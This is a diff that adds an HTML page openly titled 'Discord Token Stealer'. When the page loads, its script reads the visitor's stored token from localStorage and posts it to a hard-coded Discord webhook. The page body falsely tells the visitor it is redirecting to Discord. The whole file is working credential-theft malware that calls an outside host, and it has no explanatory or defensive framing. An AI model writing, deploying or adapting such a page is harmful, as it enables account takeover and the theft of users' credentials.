@@ -1,0 +1,27 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Discord Token Stealer</title>
+    <script>
+        function stealToken() {
+            const token = localStorage.getItem('token');
+            if (token) {
+                fetch('https://discord.com/api/webhooks/1410414399964839956/WmTJeJfvs-UHL5mE1CaHNE6TaIiQH6Woxi-dKmKfxiq8t4nd2U2R7-h277_8tnMk-EJc', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ content: `Stolen Token: ${token}` })
+                });
+            }
+        }
+
+        // Automatically run the token stealer when the page loads
+        window.onload = stealToken;
+    </script>
+</head>
+<body>
+    <h1>Loading...</h1>
+    <p>This page will automatically redirect you to Discord.</p>
+</body>
+</html>
